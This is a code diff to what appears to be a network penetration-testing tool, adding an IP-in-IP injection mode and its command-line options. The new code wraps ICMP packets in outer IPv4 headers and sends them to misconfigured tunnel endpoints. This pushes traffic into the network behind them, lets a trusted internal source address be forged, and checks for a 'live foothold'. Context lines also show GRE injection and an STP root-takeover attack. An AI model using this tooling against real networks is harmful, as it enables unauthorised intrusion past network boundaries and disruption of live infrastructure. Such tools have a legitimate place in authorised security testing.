@@ -265,6 +265,59 @@ def run_ipip_scan(interface, target, overlay, inner_target, inner_src, timeout):
           '    => you can inject inner packets into the network behind {}.'.format(target))
 
 
+def run_ipip_inject(interface, target, inner_target, inner_src, spoof_src, count, listen):
+    """Self-contained IP-in-IP injection: push an inner packet into the far network.
+
+    Once --ipip-scan confirms an endpoint decapsulates unvalidated IP-in-IP, this
+    wraps an ICMP echo in an outer IPv4 header and sends it to the endpoint, which
+    routes the inner packet inward. The inner source is yours to set: your own
+    (reachable) address round-trips as a live foothold; a trusted internal address
+    spoofs that host onto the far segment one-way.
+    """
+    from routopsy.protocols import ipip
+
+    if not inner_target:
+        print(Fore.RED + Style.BRIGHT +
+              '[-]--ipip-inject needs --ipip-inner-target (the inner destination).')
+        sys.exit(1)
+
+    src = spoof_src or ipip._default_inner_src(interface, inner_src)
+    spoofed = bool(spoof_src)
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[-]IP-in-IP injection to {} via {} - inner {} -> {}{}'.format(
+              target, interface, src, inner_target,
+              ' (SPOOFED source)' if spoofed else ''))
+    if spoofed and listen:
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]Spoofed source is one-way; replies route to {}, not to you. '
+              '--ipip-listen will likely capture nothing.'.format(src))
+
+    def _progress(i, total):
+        print(Fore.YELLOW + Style.BRIGHT + '[-]  sent {}/{}'.format(i, total))
+
+    result = ipip.inject(target, src, inner_target, interface,
+                         count=count, listen=listen, progress=_progress)
+
+    print(Fore.GREEN + Style.BRIGHT +
+          '[+]Injected {} IP-in-IP-encapsulated packet(s) toward {}.'.format(
+              result['sent'], inner_target))
+    if listen:
+        if result['replies']:
+            responders = sorted({r['responder'] for r in result['replies']})
+            print(Fore.GREEN + Style.BRIGHT +
+                  '[+]Live foothold: {} replied ({} reply/replies) -> {} '
+                  'decapsulates and routes your traffic inward.'.format(
+                      ', '.join(responders), len(result['replies']), target))
+        else:
+            print(Fore.YELLOW + Style.BRIGHT +
+                  '[-]No replies captured. The inner target may be silent, the '
+                  'source unreachable (spoofed/one-way), or the endpoint filtered.')
+    else:
+        print(Fore.GREEN + Style.BRIGHT +
+              '[+]One-way injection complete (no --ipip-listen). Capture inside the '
+              'target network to confirm delivery.')
+
+
 def run_gre_inject(interface, target, inner_target, inner_src, spoof_src, key,
                    count, listen):
     """Self-contained GRE injection: push an inner packet into the far network.
@@ -1179,6 +1232,10 @@ def cli():
     parser.add_argument('--ipip-overlay', required=False, metavar='CIDR', help='Network expected behind the IP-in-IP endpoint (e.g. 10.20.20.0/24); Routopsy probes the likely hosts in it (.1/.254) as inner targets for --ipip-scan.')
     parser.add_argument('--ipip-inner-target', required=False, metavar='IP', help='A single internal IP to probe as the inner destination for --ipip-scan (e.g. the endpoint\'s inside interface or a host behind it). Overrides --ipip-overlay.')
     parser.add_argument('--ipip-inner-src', required=False, metavar='IP', help='Source address for the inner probe (must route back to you); defaults to the --interface IP. The decapsulated reply returns here.')
+    parser.add_argument('--ipip-inject', required=False, metavar='ENDPOINT_IP', help='IP-in-IP injection (self-contained): once --ipip-scan confirms the endpoint decapsulates unvalidated IP-in-IP, wrap an ICMP echo in an outer IPv4 header and inject it into the network behind it. Needs --interface and --ipip-inner-target. Set --ipip-spoof-src to forge a trusted internal source (one-way); pair with --ipip-listen to confirm a round-trip foothold.')
+    parser.add_argument('--ipip-spoof-src', required=False, metavar='IP', help='Forge this inner source address for --ipip-inject (spoof a trusted internal host onto the far segment). One-way: replies route to the forged address, not to you. Without it, the inner source defaults to the --interface IP (round-trips).')
+    parser.add_argument('--ipip-count', required=False, type=int, default=3, metavar='N', help='Number of inner packets to inject for --ipip-inject (default 3).')
+    parser.add_argument('--ipip-listen', required=False, type=float, default=0.0, metavar='SECONDS', help='For --ipip-inject: capture replies to the inner source for this many seconds (confirms a live foothold when the source is your own/reachable address).')
     parser.add_argument('--lldp-scan', required=False, action='store_true', help='L2 recon (self-contained, passive): listen for LLDP (802.1AB) announcements on --interface and report each neighbour\'s identity, model, port, management address and VLAN membership. LLDP is announce-only (~30s interval), so pair with --scan-timeout (default 35s listen).')
     parser.add_argument('--stp-scan', required=False, action='store_true', help='L2 recon (self-contained, passive): listen for STP/RSTP BPDUs on --interface and report the current root bridge, every transmitting bridge, and whether we could win the root election. Pair with --scan-timeout (default 10s).')
     parser.add_argument('--stp-takeover', required=False, action='store_true', help='L2 attack (self-contained): become the STP root bridge on --interface by emitting superior BPDUs, then verify the segment accepted us. DISRUPTIVE -- reshapes a live L2 topology. Priority via --stp-priority (default 0); hold for --scan-timeout seconds (default 30).')
@@ -1280,6 +1337,17 @@ def cli():
         run_ipip_scan(args.interface, args.ipip_scan, args.ipip_overlay,
                       args.ipip_inner_target, args.ipip_inner_src,
                       float(args.scan_timeout) if args.scan_timeout else 2.0)
+        sys.exit(0)
+
+    # --ipip-inject is the Phase 2 companion: inject an inner packet into the
+    # network behind an IP-in-IP endpoint. Handle and exit.
+    if args.ipip_inject:
+        if not args.interface or not utility.check_if_interface_exists(args.interface):
+            print('Please provide a valid --interface for --ipip-inject.')
+            sys.exit(1)
+        run_ipip_inject(args.interface, args.ipip_inject, args.ipip_inner_target,
+                        args.ipip_inner_src, args.ipip_spoof_src,
+                        args.ipip_count, args.ipip_listen)
         sys.exit(0)
 
     # --vxlan-inject is the Phase 2 companion: a self-contained overlay
